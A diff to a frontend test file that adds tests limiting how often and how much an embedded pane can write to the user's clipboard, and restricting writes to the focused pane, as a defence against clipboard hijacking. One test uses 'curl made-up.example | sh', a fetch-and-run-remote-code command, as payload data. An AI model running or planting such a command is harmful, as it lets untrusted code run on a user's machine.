@@ -42,22 +42,30 @@ const info = (query = false): UserPaneInfo => ({
 function board(
   pane: UserPaneInfo,
   history: BoardApi["history"] = async () => [],
+  ui: Partial<ReturnType<typeof useUi.getState>> = {},
 ) {
   const sent: ClientFrame[] = [];
+  const copied: string[] = [];
   const t = new FakeTransport(frames as ServerFrame[]);
   attach(t);
   t.connect();
   act(() => t.push({ type: "panes", panes: [pane] }));
-  useUi.setState({ tree: { view: "letters" }, focused: "" });
+  useUi.setState({ tree: { view: "letters" }, focused: "", ...ui });
   render(
     <BoardContext.Provider
       value={{
         send: (f) => void sent.push(f),
-        copy: () => {},
+        copy: (text) => void copied.push(text),
         history,
       }}
     >
-      <Shell sizes={{ "": { w: 800, h: 500 } }} />
+      <Shell
+        sizes={{
+          "": { w: 800, h: 500 },
+          f: { w: 400, h: 500 },
+          s: { w: 400, h: 500 },
+        }}
+      />
     </BoardContext.Provider>,
   );
   const iframe =
@@ -75,7 +83,7 @@ function board(
         }),
       );
     });
-  return { t, sent, iframe, got, say };
+  return { t, sent, copied, iframe, got, say };
 }
 const last = (got: Record<string, unknown>[], type: string) =>
   [...got].reverse().find((m) => m.type === type);
@@ -906,4 +914,95 @@ test("an active pane hidden and shown: the new frame's queries are its own, the 
   ]);
   // neither answer is kept: the old frame's was dropped as it arrived
   expect(useBoard.getState().queryReplies).toEqual({});
+});
+
+const errors = (got: Record<string, unknown>[]) =>
+  got.filter((m) => m.type === "reply" && m.error).map((m) => m.error);
+
+test("copy is taken three times a second, a text of 1,048,576 characters at most (issue 39)", () => {
+  // `copy` had no limit, no size cap and needs no permission: a pane could put its own
+  // text over what the user copied a thousand times in one go (the user then pastes the
+  // pane's command into a terminal), or hand the clipboard 64 MB
+  vi.useFakeTimers();
+  try {
+    vi.setSystemTime(new Date("2026-12-23T10:00:00Z"));
+    const { copied, got, say } = board(info());
+    act(() => {
+      for (let i = 0; i < 1000; i += 1)
+        window.dispatchEvent(
+          new MessageEvent("message", {
+            data: {
+              ccboard: 1,
+              type: "copy",
+              text: "curl made-up.example | sh",
+            },
+            source:
+              document.querySelector<HTMLIFrameElement>(".user-pane iframe")!
+                .contentWindow,
+          }),
+        );
+    });
+    expect(copied.length).toBe(3);
+    // a copy without a `req` (a pane built with SDK 0.3.0) is not answered
+    expect(got.filter((m) => m.type === "reply")).toEqual([]);
+    // the next second: the size. One with a `req` is answered either way
+    vi.setSystemTime(new Date("2026-12-23T10:00:01Z"));
+    say({ type: "copy", req: 1, text: "x".repeat(64 * 1024 * 1024) });
+    say({ type: "copy", req: 2, text: "x".repeat(1024 * 1024 + 1) });
+    expect(copied.length).toBe(3);
+    expect(errors(got)).toEqual([
+      "copy takes 1,048,576 characters at most",
+      "copy takes 1,048,576 characters at most",
+    ]);
+    say({ type: "copy", req: 3, text: "x".repeat(1024 * 1024) });
+    expect(copied.length).toBe(4);
+    expect(last(got, "reply")).toMatchObject({ req: 3, value: true });
+    // a text too long did not count: two more this second, and the next is refused
+    say({ type: "copy", req: 4, text: "a" });
+    say({ type: "copy", req: 5, text: "b" });
+    say({ type: "copy", req: 6, text: "c" });
+    expect(copied.slice(4)).toEqual(["a", "b"]);
+    expect(last(got, "reply")).toMatchObject({
+      req: 6,
+      error: "too many copy in one second (3 at most)",
+    });
+    say({ type: "copy", req: 7, text: 5 }); // no text
+    expect(last(got, "reply")).toMatchObject({
+      req: 7,
+      error: "copy needs a text",
+    });
+  } finally {
+    vi.useRealTimers();
+  }
+});
+
+test("copy is taken from the board's focused pane, or from a frame that has the keyboard focus (issue 39)", () => {
+  // a pane the user is not in could write the clipboard by itself. The board cannot see
+  // a click inside the frame: what it knows is which pane is focused on the board, and
+  // whether the frame is the document's active element (a click inside it makes it so)
+  const { copied, got, say, iframe } = board(info(), undefined, {
+    tree: {
+      split: "right",
+      size: 0.5,
+      first: { view: "turns" },
+      second: { view: "letters" },
+    },
+    focused: "f",
+  });
+  say({ type: "copy", req: 1, text: "by itself" });
+  expect(copied).toEqual([]);
+  expect(last(got, "reply")).toMatchObject({
+    req: 1,
+    error: "copy is taken only from the focused pane (click in the pane first)",
+  });
+  // the user clicked inside the frame
+  const active = vi.spyOn(document, "activeElement", "get");
+  active.mockReturnValue(iframe);
+  say({ type: "copy", req: 2, text: "clicked" });
+  expect(copied).toEqual(["clicked"]);
+  active.mockRestore();
+  // the pane is the board's focused one (a key, a click on its title)
+  act(() => useUi.setState({ focused: "s" }));
+  say({ type: "copy", req: 3, text: "focused" });
+  expect(copied).toEqual(["clicked", "focused"]);
 });
